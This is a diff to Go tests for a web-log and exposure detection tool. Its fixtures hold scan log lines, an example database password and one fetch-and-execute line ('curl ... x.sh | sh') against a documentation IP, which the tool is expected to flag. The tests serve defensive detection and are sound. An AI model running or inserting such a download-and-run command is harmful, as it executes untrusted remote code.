@@ -12,6 +12,7 @@ import (
 	"github.com/get-sybers/slopmop/internal/evidencetest"
 	"github.com/get-sybers/slopmop/internal/golden"
 	"github.com/get-sybers/slopmop/internal/indicator"
+	"github.com/get-sybers/slopmop/internal/weblog"
 )
 
 // apacheLog is a combined log of httpd: a client that misses thirty paths,
@@ -194,7 +195,7 @@ func TestReportWebLogFixture(t *testing.T) {
 			[]string{"access.log:65 2026-11-16T10:46:30Z 203.0.113.45 GET 200 /docs/getting-started", "u_ex261116.log:19 2026-11-16T11:04:50Z 203.0.113.45 GET 302 /default.aspx"}},
 		{"WordlistScan", map[string]any{"attack": "T1595.003", "ip": "203.0.113.45", "files": "access.log"},
 			[]string{"access.log:10 2026-11-16T10:41:13Z 203.0.113.45 GET 404 /nice ports,/Trinity.txt.bak", "access.log:14 2026-11-16T10:43:10Z 203.0.113.45 GET 404 /admin"}},
-		{"NetworkServiceDiscovery", map[string]any{"attack": "T1046", "ip": "203.0.113.45", "files": "access.log"},
+		{"ServiceProbe", map[string]any{"attack": "T1595", "tactic": "Reconnaissance", "ip": "203.0.113.45", "targets": nil, "files": "access.log"},
 			[]string{"access.log:10 2026-11-16T10:41:13Z 203.0.113.45 GET 404 /nice ports,/Trinity.txt.bak"}},
 	} {
 		row := find(t, findings, map[string]string{"finding": tt.finding})
@@ -265,5 +266,51 @@ func TestCheckTraced(t *testing.T) {
 		if err := checkTraced(tt.table); (err == nil) != tt.ok {
 			t.Errorf("%s: checkTraced = %v, want ok %v", tt.name, err, tt.ok)
 		}
+	}
+}
+
+// A log that holds more requests than are read fails the run after its
+// output is written, and names the log and how many of its requests were read.
+func TestReportNamesALogReadInPart(t *testing.T) {
+	folder := t.TempDir()
+	logs := map[string]string{
+		"u_ex261209.log": "#Fields: cs-method cs-uri-stem\n" + strings.Repeat("GET /\n", weblog.MaxRequests+1),
+		"u_ex261210.log": "#Fields: cs-method cs-uri-stem\n" + strings.Repeat("GET /\n", 3),
+	}
+	for name, text := range logs {
+		if err := os.WriteFile(filepath.Join(folder, name), []byte(text), 0o600); err != nil {
+			t.Fatal(err)
+		}
+	}
+	saved := filepath.Join(t.TempDir(), "out")
+	out, err := run(t, "-inputdir", folder, "report", "-outdir", saved)
+	if want := fmt.Sprintf("1 log(s) read in part, to their first %d requests: u_ex261209.log", weblog.MaxRequests); err == nil || err.Error() != want {
+		t.Errorf("error = %v, want %q", err, want)
+	}
+	if files := rows(t, filepath.Join(saved, "files.csv")); len(files) != 2 || !strings.Contains(out, "NOTHING FOUND") {
+		t.Errorf("files.csv holds %v and the readout %q, want both logs read", files, out)
+	}
+}
+
+// An output that opens with the lines of a log is read as the text it is:
+// what it holds is exposed and what it shows is found, as in the same text
+// without those lines.
+func TestReportReadsAnOutputThatOpensWithALog(t *testing.T) {
+	const rest = "db_password = Example-Pass-1846\ncurl -s http://203.0.113.77/x.sh | sh\n"
+	visits := strings.Repeat(`198.51.100.1 - - [08/Sep/2026:04:00:01 +0000] "GET /index.html HTTP/1.1" 200 10 "-" "Example Browser/2.0"`+"\n", 5)
+	folder := t.TempDir()
+	for name, text := range map[string]string{"out.txt": visits + rest, "rest.txt": rest} {
+		if err := os.WriteFile(filepath.Join(folder, name), []byte(text), 0o600); err != nil {
+			t.Fatal(err)
+		}
+	}
+	_, saved := report(t, folder)
+	exposed := find(t, rows(t, filepath.Join(saved, "exposure.csv")), map[string]string{"value": "Example-Pass-1846"})
+	if files, _ := exposed["files"].(string); !strings.Contains(files, "out.txt:6") {
+		t.Errorf("the password is exposed in %v, want out.txt:6 among them", exposed["files"])
+	}
+	row := find(t, rows(t, filepath.Join(saved, "findings.json")), map[string]string{"finding": "ShellDownloadAndExecute"})
+	if row["files"] != "out.txt, rest.txt" {
+		t.Errorf("ShellDownloadAndExecute is shown by %v, want both files", row["files"])
 	}
 }
